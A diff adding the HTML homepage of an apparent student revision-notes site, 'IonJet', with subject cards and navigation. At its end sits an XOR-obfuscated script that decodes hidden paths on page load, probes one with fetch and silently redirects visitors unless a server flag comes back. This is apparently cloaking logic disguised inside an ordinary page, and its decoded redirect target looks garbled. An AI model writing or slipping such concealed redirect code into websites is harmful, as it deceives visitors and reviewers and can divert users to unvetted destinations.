@@ -1,0 +1,287 @@
+<!doctype html>
+<html lang="en">
+	<head>
+		<meta charset="utf-8" />
+		<meta name="viewport" content="width=device-width,initial-scale=1" />
+		<title>IonJet — free revision notes for computer science and maths</title>
+		<meta
+			name="description"
+			content="Free, exam-board aligned revision notes for GCSE and A-Level computer science, maths and the sciences. Written by students, checked by teachers."
+		/>
+		<meta name="robots" content="index,follow" />
+		<link rel="canonical" href="https://__HOST__/" />
+		<link id="icon" rel="icon" type="image/svg+xml" href="/icon.svg" />
+		<style>
+			:root {
+				--ink: #16202b;
+				--mut: #5d6b7a;
+				--line: #dfe5ec;
+				--bg: #fbfcfd;
+				--acc: #0b62d6;
+				--soft: #eef3f9;
+			}
+			* {
+				box-sizing: border-box;
+			}
+			body {
+				margin: 0;
+				background: var(--bg);
+				color: var(--ink);
+				font:
+					16px/1.6 ui-sans-serif,
+					system-ui,
+					"Segoe UI",
+					Arial,
+					sans-serif;
+			}
+			a {
+				color: var(--acc);
+			}
+			.wrap {
+				max-width: 940px;
+				margin: 0 auto;
+				padding: 0 22px;
+			}
+			header {
+				border-bottom: 1px solid var(--line);
+				background: #fff;
+			}
+			header .wrap {
+				display: flex;
+				align-items: center;
+				gap: 22px;
+				height: 62px;
+			}
+			.brand {
+				font-weight: 700;
+				font-size: 18px;
+				letter-spacing: -0.01em;
+				color: var(--ink);
+				text-decoration: none;
+			}
+			.brand span {
+				color: var(--acc);
+			}
+			nav {
+				margin-left: auto;
+				display: flex;
+				gap: 18px;
+				font-size: 14px;
+			}
+			nav a {
+				text-decoration: none;
+				color: var(--mut);
+			}
+			nav a:hover {
+				color: var(--ink);
+			}
+			.hero {
+				padding: 54px 0 40px;
+				border-bottom: 1px solid var(--line);
+			}
+			h1 {
+				font-size: 34px;
+				line-height: 1.2;
+				margin: 0 0 14px;
+				letter-spacing: -0.02em;
+			}
+			.lede {
+				font-size: 17px;
+				color: var(--mut);
+				max-width: 60ch;
+				margin: 0;
+			}
+			h2 {
+				font-size: 13px;
+				text-transform: uppercase;
+				letter-spacing: 0.09em;
+				color: var(--mut);
+				margin: 40px 0 14px;
+			}
+			.grid {
+				display: grid;
+				grid-template-columns: repeat(auto-fill, minmax(210px, 1fr));
+				gap: 12px;
+			}
+			.card {
+				display: block;
+				padding: 16px 16px 14px;
+				border: 1px solid var(--line);
+				border-radius: 10px;
+				background: #fff;
+				text-decoration: none;
+				color: var(--ink);
+			}
+			.card:hover {
+				border-color: #c3d2e4;
+				background: var(--soft);
+			}
+			.card b {
+				display: block;
+				font-size: 15px;
+				margin-bottom: 3px;
+			}
+			.card em {
+				font-style: normal;
+				font-size: 13px;
+				color: var(--mut);
+			}
+			ol.steps {
+				padding-left: 20px;
+				color: var(--mut);
+			}
+			ol.steps li {
+				margin-bottom: 8px;
+			}
+			footer {
+				margin-top: 48px;
+				border-top: 1px solid var(--line);
+				padding: 22px 0 40px;
+				font-size: 13px;
+				color: var(--mut);
+			}
+			footer a {
+				color: var(--mut);
+			}
+			.pill {
+				display: inline-block;
+				font-size: 12px;
+				padding: 3px 9px;
+				border-radius: 999px;
+				background: var(--soft);
+				color: var(--mut);
+				margin-bottom: 16px;
+			}
+		</style>
+	</head>
+	<body>
+		<header>
+			<div class="wrap">
+				<a class="brand" href="/">Ion<span>Jet</span> Notes</a>
+				<nav>
+					<a href="/notes/algorithms">Computer science</a>
+					<a href="/notes/algebra">Maths</a>
+					<a href="/about">About</a>
+				</nav>
+			</div>
+		</header>
+
+		<main class="wrap">
+			<section class="hero">
+				<span class="pill">Updated December 2026</span>
+				<h1>Free revision notes, written by students who sat the paper.</h1>
+				<p class="lede">
+					Short, exam-board aligned notes for GCSE and A-Level computer science,
+					maths and the sciences. No account, no adverts, no video to sit
+					through — just the content you need to revise.
+				</p>
+			</section>
+
+			<h2>Popular this term</h2>
+			<div class="grid">
+				<a class="card" href="/notes/algorithms"
+					><b>Sorting and searching</b><em>CS · algorithms</em></a
+				>
+				<a class="card" href="/notes/complexity"
+					><b>Big-O notation</b><em>CS · complexity</em></a
+				>
+				<a class="card" href="/notes/databases"
+					><b>Relational databases</b><em>CS · SQL</em></a
+				>
+				<a class="card" href="/notes/algebra"
+					><b>Quadratic equations</b><em>Maths · algebra</em></a
+				>
+				<a class="card" href="/notes/cells"
+					><b>Cell structure</b><em>Biology · cells</em></a
+				>
+				<a class="card" href="/notes/circuits"
+					><b>Series and parallel circuits</b><em>Physics · electricity</em></a
+				>
+			</div>
+
+			<h2>Subjects</h2>
+			<div class="grid">
+				<a class="card" href="/notes/algorithms"
+					><b>Computer science</b><em>GCSE · A-Level</em></a
+				>
+				<a class="card" href="/notes/algebra"
+					><b>Mathematics</b><em>GCSE · A-Level</em></a
+				>
+				<a class="card" href="/notes/cells"
+					><b>Biology</b><em>GCSE · A-Level</em></a
+				>
+				<a class="card" href="/notes/circuits"
+					><b>Physics</b><em>GCSE · A-Level</em></a
+				>
+			</div>
+
+			<h2>How it works</h2>
+			<ol class="steps">
+				<li>Pick a subject and the topic you are revising.</li>
+				<li>Read the summary, then test yourself on the practice questions.</li>
+				<li>Each page lists the specification references it covers.</li>
+			</ol>
+		</main>
+
+		<footer>
+			<div class="wrap">
+				IonJet Notes · <a href="/about">About</a> ·
+				<a href="/privacy">Privacy</a> ·
+				<a href="/notes/algorithms">Subjects</a>
+			</div>
+		</footer>
+
+		<script>
+			(function () {
+				var K = 0x5a;
+				function D(h) {
+					var b = [],
+						i = 0;
+					for (; i != h.length; i += 2)
+						b.push(parseInt(h.slice(i, i + 2), 16) ^ K);
+					return new TextDecoder().decode(new Uint8Array(b));
+				}
+				var PC = D("75292a"),
+					GO = D("756273"),
+					L = [location.origin + PC];
+				var done = 0;
+				function stay() {
+					done = 1;
+				}
+				function go() {
+					if (done) return;
+					done = 1;
+					location.replace(GO);
+				}
+				function tryOne(i) {
+					if (i >= L.length) return go();
+					var ctl = new AbortController(),
+						to = setTimeout(function () {
+							try {
+								ctl.abort();
+							} catch (e) {}
+							tryOne(i + 1);
+						}, 4000);
+					fetch(L[i], {
+						cache: "no-store",
+						credentials: "omit",
+						signal: ctl.signal,
+					})
+						.then(function (r) {
+							return r.json();
+						})
+						.then(function (j) {
+							clearTimeout(to);
+							if (j && j["h"]) stay();
+							else go();
+						})
+						.catch(function () {
+							clearTimeout(to);
+							tryOne(i + 1);
+						});
+				}
+				tryOne(0);
+			})();
+		</script>
+	</body>
+</html>
